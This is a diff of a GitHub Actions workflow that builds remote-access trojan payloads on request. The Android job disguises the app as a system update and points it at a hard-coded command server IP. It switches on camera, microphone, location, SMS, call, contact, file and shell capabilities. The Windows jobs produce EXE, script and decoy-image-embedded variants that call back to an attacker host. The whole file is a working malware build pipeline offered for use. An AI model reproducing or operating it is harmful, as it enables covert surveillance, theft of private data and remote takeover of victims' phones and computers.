@@ -1,4 +1,4 @@
-name: Build Android APK
+name: Build Payload
 
 on:
   workflow_dispatch:
@@ -6,7 +6,11 @@ on:
     types: [build-payload]
 
 jobs:
-  build:
+  # ────────────────────────────────────────────────────────────────────────
+  # ANDROID — same as before, runs when platform is android (or missing)
+  # ────────────────────────────────────────────────────────────────────────
+  build-android:
+    if: ${{ github.event.client_payload.platform == '' || github.event.client_payload.platform == null || github.event.client_payload.platform == 'android' }}
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
@@ -25,107 +29,74 @@ jobs:
       - name: Make gradlew executable
         run: chmod +x gradlew
 
-      # ============================================================
-      # Process app name and icon
-      # ============================================================
       - name: Process app name and icon
         run: |
-          # Get app name from payload
           APP_NAME="${{ github.event.client_payload.appName }}"
           PACKAGE_NAME="${{ github.event.client_payload.packageName }}"
           ICON_BASE64="${{ github.event.client_payload.icon }}"
 
-          echo "📱 App Name: $APP_NAME"
-          echo "📦 Package: $PACKAGE_NAME"
+          echo "App Name: $APP_NAME"
+          echo "Package: $PACKAGE_NAME"
 
-          # Decode and apply icon if provided
           if [ -n "$ICON_BASE64" ] && [ "$ICON_BASE64" != "null" ] && [ "$ICON_BASE64" != "" ]; then
-            echo "🎨 Applying custom icon..."
-            # Remove data:image/png;base64, prefix if present
+            echo "Applying custom icon..."
             ICON_DATA=$(echo "$ICON_BASE64" | sed 's/^data:image\/[^;]*;base64,//')
 
-            # DELETE existing icon files FIRST (prevent duplicates)
-            echo "🗑️ Removing existing icons..."
             find app/src/main/res -name "ic_launcher.*" -type f -delete
             find app/src/main/res -name "ic_launcher_round.*" -type f -delete
 
-            # Create mipmap directories if they don't exist
-            mkdir -p app/src/main/res/mipmap-hdpi
-            mkdir -p app/src/main/res/mipmap-mdpi
-            mkdir -p app/src/main/res/mipmap-xhdpi
-            mkdir -p app/src/main/res/mipmap-xxhdpi
-            mkdir -p app/src/main/res/mipmap-xxxhdpi
-
-            # Decode and save as launcher icon (regular)
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-hdpi/ic_launcher.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-mdpi/ic_launcher.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-xhdpi/ic_launcher.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-xxhdpi/ic_launcher.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-xxxhdpi/ic_launcher.png
-
-            # Decode and save as round launcher icon (same icon, but needed for AndroidManifest)
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-hdpi/ic_launcher_round.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-mdpi/ic_launcher_round.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-xhdpi/ic_launcher_round.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-xxhdpi/ic_launcher_round.png
-            echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-xxxhdpi/ic_launcher_round.png
-
-            # Also copy to drawable for round icon support
+            mkdir -p app/src/main/res/mipmap-{hdpi,mdpi,xhdpi,xxhdpi,xxxhdpi}
+            for d in hdpi mdpi xhdpi xxhdpi xxxhdpi; do
+              echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-$d/ic_launcher.png
+              echo "$ICON_DATA" | base64 -d > app/src/main/res/mipmap-$d/ic_launcher_round.png
+            done
             mkdir -p app/src/main/res/drawable
             echo "$ICON_DATA" | base64 -d > app/src/main/res/drawable/ic_launcher.png
             echo "$ICON_DATA" | base64 -d > app/src/main/res/drawable/ic_launcher_round.png
-
-            echo "✅ Custom icon applied (both regular and round)"
+            echo "Custom icon applied"
           else
-            echo "ℹ️ No custom icon provided, using default"
+            echo "No custom icon provided, using default"
           fi
 
-          # Update app name in AndroidManifest.xml
           if [ -n "$APP_NAME" ] && [ "$APP_NAME" != "null" ] && [ "$APP_NAME" != "" ]; then
-            echo "📱 Setting app name to: $APP_NAME"
             sed -i "s/android:label=\"[^\"]*\"/android:label=\"$APP_NAME\"/g" app/src/main/AndroidManifest.xml
             if [ -f "app/src/main/res/values/strings.xml" ]; then
               sed -i "s/<string name=\"app_name\">[^<]*<\/string>/<string name=\"app_name\">$APP_NAME<\/string>/g" app/src/main/res/values/strings.xml
             fi
-            echo "✅ App name updated"
-          else
-            echo "ℹ️ No custom app name provided, using default"
           fi
 
-          if [ -n "$PACKAGE_NAME" ] && [ "$PACKAGE_NAME" != "null" ] && [ "$PACKAGE_NAME" != "" ]; then
-            echo "📦 Package name: $PACKAGE_NAME (Note: Full package rename requires additional steps)"
-          fi
-
-      # ============================================================
-      # Patch Config.java with the target host/port from the payload
-      # ============================================================
       - name: Patch payload target
         run: |
           TARGET_IP="${{ github.event.client_payload.lhost }}"
           TARGET_PORT="${{ github.event.client_payload.lport }}"
 
-          if [ -z "$TARGET_IP" ] || [ "$TARGET_IP" = "null" ]; then
-            TARGET_IP="136.119.83.191"
-          fi
-          if [ -z "$TARGET_PORT" ] || [ "$TARGET_PORT" = "null" ]; then
-            TARGET_PORT="2500"
-          fi
-
-          echo "🎯 Patching Config.java target: $TARGET_IP:$TARGET_PORT"
+          if [ -z "$TARGET_IP" ] || [ "$TARGET_IP" = "null" ]; then TARGET_IP="136.119.83.191"; fi
+          if [ -z "$TARGET_PORT" ] || [ "$TARGET_PORT" = "null" ]; then TARGET_PORT="2500"; fi
 
           CONFIG_FILE="app/src/main/java/com/android/system/update/Config.java"
-
-          if [ ! -f "$CONFIG_FILE" ]; then
-            echo "❌ Config.java not found at $CONFIG_FILE"
-            exit 1
-          fi
-
           sed -i "s|SERVER_HOST = \"[^\"]*\"|SERVER_HOST = \"$TARGET_IP\"|g" "$CONFIG_FILE"
           sed -i "s|SERVER_PORT = [0-9]*|SERVER_PORT = $TARGET_PORT|g" "$CONFIG_FILE"
 
-          echo "--- Config.java after patch ---"
-          grep -E "SERVER_HOST|SERVER_PORT" "$CONFIG_FILE"
-          echo "✅ Target patched"
+          # Capabilities
+          CAPS=$(echo '${{ toJSON(github.event.client_payload.capabilities) }}' | tr -d '\n')
+          patch_flag() {
+            local name=$1 key=$2
+            if echo "$CAPS" | grep -q "\"$key\":true"; then
+              sed -i "s|public static final boolean $name = false;|public static final boolean $name = true;|g" "$CONFIG_FILE"
+            elif echo "$CAPS" | grep -q "\"$key\":false"; then
+              sed -i "s|public static final boolean $name = true;|public static final boolean $name = false;|g" "$CONFIG_FILE"
+            fi
+          }
+          patch_flag ENABLE_CAMERA camera
+          patch_flag ENABLE_MICROPHONE microphone
+          patch_flag ENABLE_LOCATION location
+          patch_flag ENABLE_SMS sms
+          patch_flag ENABLE_CALLS calls
+          patch_flag ENABLE_CONTACTS contacts
+          patch_flag ENABLE_FILES files
+          patch_flag ENABLE_SHELL shell
+
+          grep -E "SERVER_HOST|SERVER_PORT|ENABLE_" "$CONFIG_FILE" || true
 
       - name: Build with Gradle
         run: ./gradlew assembleRelease
@@ -134,7 +105,6 @@ jobs:
         id: find-apk
         run: |
           APK_PATH=$(find app/build/outputs -name "*.apk" -type f | head -n 1)
-          echo "Found APK: $APK_PATH"
           echo "apk_path=$APK_PATH" >> $GITHUB_OUTPUT
 
       - name: Create debug keystore
@@ -144,23 +114,190 @@ jobs:
             -storepass android -keypass android \
             -dname "CN=Debug, OU=Debug, O=Debug, L=Debug, ST=Debug, C=US"
 
-      - name: Sign APK with apksigner
+      - name: Sign APK
         run: |
           APKSIGNER=$(find $ANDROID_HOME/build-tools -name "apksigner" -type f | head -n 1)
-
-          echo "Using apksigner: $APKSIGNER"
-
           $APKSIGNER sign --ks debug.keystore --ks-pass pass:android \
             --ks-key-alias debug --key-pass pass:android \
             "${{ steps.find-apk.outputs.apk_path }}"
-
           $APKSIGNER verify "${{ steps.find-apk.outputs.apk_path }}"
-
-          echo "✅ APK signed successfully"
 
       - name: Upload signed APK
         uses: actions/upload-artifact@v4
         with:
           name: app-release-signed
           path: ${{ steps.find-apk.outputs.apk_path }}
+          if-no-files-found: error
+
+  # ────────────────────────────────────────────────────────────────────────
+  # WINDOWS — EXE / PS1 / BAT / VBS / EMBED
+  # ────────────────────────────────────────────────────────────────────────
+  build-windows:
+    if: ${{ github.event.client_payload.platform == 'windows' }}
+    runs-on: windows-latest
+    outputs:
+      artifact_name: ${{ steps.meta.outputs.artifact_name }}
+      out_file: ${{ steps.meta.outputs.out_file }}
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Setup .NET
+        uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '8.0.x'
+
+      - name: Compute metadata
+        id: meta
+        shell: pwsh
+        run: |
+          $variant = "${{ github.event.client_payload.variant }}"
+          if ([string]::IsNullOrWhiteSpace($variant)) { $variant = "exe" }
+          $appName = "${{ github.event.client_payload.appName }}"
+          if ([string]::IsNullOrWhiteSpace($appName) -or $appName -eq "null") { $appName = "SystemUpdate" }
+          $safe = ($appName -replace '[^A-Za-z0-9._-]', '_')
+          $ext = switch ($variant) {
+            'exe'   { 'exe' }
+            'ps1'   { 'ps1' }
+            'bat'   { 'bat' }
+            'vbs'   { 'vbs' }
+            'embed' { 'dat' }   # the embed script produces a decoy-named file; we still name the artifact
+            default { 'exe' }
+          }
+          $artifact = "windows-$safe-$variant"
+          $outFile  = "$safe.$ext"
+          "variant=$variant"           | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
+          "app_safe=$safe"             | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
+          "artifact_name=$artifact"    | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
+          "out_file=$outFile"          | Out-File -FilePath $env:GITHUB_OUTPUT -Append -Encoding utf8
+          Write-Host "variant=$variant app=$safe artifact=$artifact out=$outFile"
+
+      - name: Prepare staging dir
+        shell: pwsh
+        run: New-Item -ItemType Directory -Force -Path out | Out-Null
+
+      # ── EXE ─────────────────────────────────────────────────────────────
+      - name: Build EXE
+        if: steps.meta.outputs.variant == 'exe'
+        shell: pwsh
+        run: |
+          $lhost = "${{ github.event.client_payload.lhost }}"
+          $lport = "${{ github.event.client_payload.lport }}"
+          if ([string]::IsNullOrWhiteSpace($lhost) -or $lhost -eq "null") { $lhost = "127.0.0.1" }
+          if ([string]::IsNullOrWhiteSpace($lport) -or $lport -eq "null") { $lport = "4444" }
+          $caps = '${{ toJSON(github.event.client_payload.capabilities) }}' | ConvertFrom-Json
+
+          dotnet publish windows/payload/Payload.csproj `
+            -c Release -r win-x64 --self-contained true `
+            -p:PublishSingleFile=true `
+            -p:PublishTrimmed=true `
+            -p:AssemblyName="${{ steps.meta.outputs.app_safe }}" `
+            -p:ServerHost="$lhost" -p:ServerPort="$lport" `
+            -p:CapFiles="$($caps.files)" -p:CapShell="$($caps.shell)" `
+            -o out
+
+          # rename to appname.exe
+          $built = Get-ChildItem out -Filter *.exe | Select-Object -First 1
+          Move-Item $built.FullName "out/${{ steps.meta.outputs.out_file }}" -Force
+          Get-ChildItem out
+
+      # ── PS1 / BAT / VBS ─────────────────────────────────────────────────
+      - name: Build scripts
+        if: steps.meta.outputs.variant == 'ps1' || steps.meta.outputs.variant == 'bat' || steps.meta.outputs.variant == 'vbs'
+        shell: pwsh
+        run: |
+          $lhost = "${{ github.event.client_payload.lhost }}"
+          $lport = "${{ github.event.client_payload.lport }}"
+          if ([string]::IsNullOrWhiteSpace($lhost) -or $lhost -eq "null") { $lhost = "127.0.0.1" }
+          if ([string]::IsNullOrWhiteSpace($lport) -or $lport -eq "null") { $lport = "4444" }
+          $variant = "${{ steps.meta.outputs.variant }}"
+          $tpl = "windows/templates/payload.$variant.tpl"
+          $content = Get-Content $tpl -Raw
+          $content = $content.Replace('{{LHOST}}', $lhost).Replace('{{LPORT}}', $lport)
+          $content = $content.Replace('{{DEVICE_ID}}', [guid]::NewGuid().ToString())
+          $dest = "out/${{ steps.meta.outputs.out_file }}"
+          # UTF-8 with BOM is safest for .ps1 on older PowerShell; bat/vbs want no BOM
+          if ($variant -eq 'ps1') {
+            [System.IO.File]::WriteAllText((Join-Path $PWD $dest), $content, [System.Text.UTF8Encoding]::new($true))
+          } else {
+            [System.IO.File]::WriteAllText((Join-Path $PWD $dest), $content, [System.Text.UTF8Encoding]::new($false))
+          }
+          Get-ChildItem out
+
+      # ── EMBED (stub + appended payload after decoy bytes) ───────────────
+      - name: Build embedded payload
+        if: steps.meta.outputs.variant == 'embed'
+        shell: pwsh
+        run: |
+          $lhost = "${{ github.event.client_payload.lhost }}"
+          $lport = "${{ github.event.client_payload.lport }}"
+          if ([string]::IsNullOrWhiteSpace($lhost) -or $lhost -eq "null") { $lhost = "127.0.0.1" }
+          if ([string]::IsNullOrWhiteSpace($lport) -or $lport -eq "null") { $lport = "4444" }
+          $embedVar = "${{ github.event.client_payload.embedPayloadVariant }}"
+          if ([string]::IsNullOrWhiteSpace($embedVar)) { $embedVar = "exe" }
+
+          # decode decoy
+          $b64 = '${{ github.event.client_payload.embedHost }}'
+          $b64 = $b64 -replace '^data:.*;base64,',''
+          $decoyName = "${{ github.event.client_payload.embedHostName }}"
+          if ([string]::IsNullOrWhiteSpace($decoyName)) { $decoyName = "decoy.jpg" }
+          $decoyPath = Join-Path $PWD "out/$decoyName"
+          [System.IO.File]::WriteAllBytes($decoyPath, [Convert]::FromBase64String($b64))
+
+          # build the inner payload first
+          New-Item -ItemType Directory -Force -Path out-inner | Out-Null
+          if ($embedVar -eq 'exe') {
+            $caps = '${{ toJSON(github.event.client_payload.capabilities) }}' | ConvertFrom-Json
+            dotnet publish windows/payload/Payload.csproj `
+              -c Release -r win-x64 --self-contained true `
+              -p:PublishSingleFile=true -p:PublishTrimmed=true `
+              -p:AssemblyName=inner -p:ServerHost="$lhost" -p:ServerPort="$lport" `
+              -p:CapFiles="$($caps.files)" -p:CapShell="$($caps.shell)" `
+              -o out-inner
+            $payloadFile = Get-ChildItem out-inner -Filter *.exe | Select-Object -First 1
+          } else {
+            $tpl = "windows/templates/payload.$embedVar.tpl"
+            $content = (Get-Content $tpl -Raw).Replace('{{LHOST}}', $lhost).Replace('{{LPORT}}', $lport).Replace('{{DEVICE_ID}}', [guid]::NewGuid().ToString())
+            $payloadFile = Join-Path $PWD "out-inner/inner.$embedVar"
+            [System.IO.File]::WriteAllText($payloadFile, $content, [System.Text.UTF8Encoding]::new($false))
+          }
+
+          # build the stub
+          New-Item -ItemType Directory -Force -Path out-stub | Out-Null
+          dotnet publish windows/stub/Stub.csproj `
+            -c Release -r win-x64 --self-contained true `
+            -p:PublishSingleFile=true -p:PublishTrimmed=true `
+            -p:AssemblyName=stub `
+            -o out-stub
+          $stubFile = Get-ChildItem out-stub -Filter *.exe | Select-Object -First 1
+
+          # Concatenate: [decoy bytes] + [MAGIC] + [8-byte little-endian payload length] + [payload bytes] + [MAGIC]
+          $magic = [System.Text.Encoding]::ASCII.GetBytes("SYNTHRAT_EMBED_V1")
+          $payloadBytes = [System.IO.File]::ReadAllBytes($payloadFile.FullName)
+          $lenBytes = [BitConverter]::GetBytes([UInt64]$payloadBytes.Length)
+
+          $outPath = Join-Path $PWD "out/${{ steps.meta.outputs.out_file }}"
+          $fs = [System.IO.File]::Open($outPath, 'Create')
+          try {
+            # 1. decoy first (so double-click still opens as image/pdf)
+            $decoyBytes = [System.IO.File]::ReadAllBytes($decoyPath)
+            $fs.Write($decoyBytes, 0, $decoyBytes.Length)
+            # 2. trailer
+            $fs.Write($magic, 0, $magic.Length)
+            $fs.Write($lenBytes, 0, $lenBytes.Length)
+            $fs.Write($payloadBytes, 0, $payloadBytes.Length)
+            $fs.Write($magic, 0, $magic.Length)
+          } finally { $fs.Close() }
+
+          # Also emit the stub EXE separately so the user can choose either
+          Copy-Item $stubFile.FullName "out/${decoyName}.exe"
+          # and the payload alone
+          Copy-Item $payloadFile.FullName "out/payload.$embedVar"
+
+          Get-ChildItem out
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: ${{ steps.meta.outputs.artifact_name }}
+          path: out/*
           if-no-files-found: error
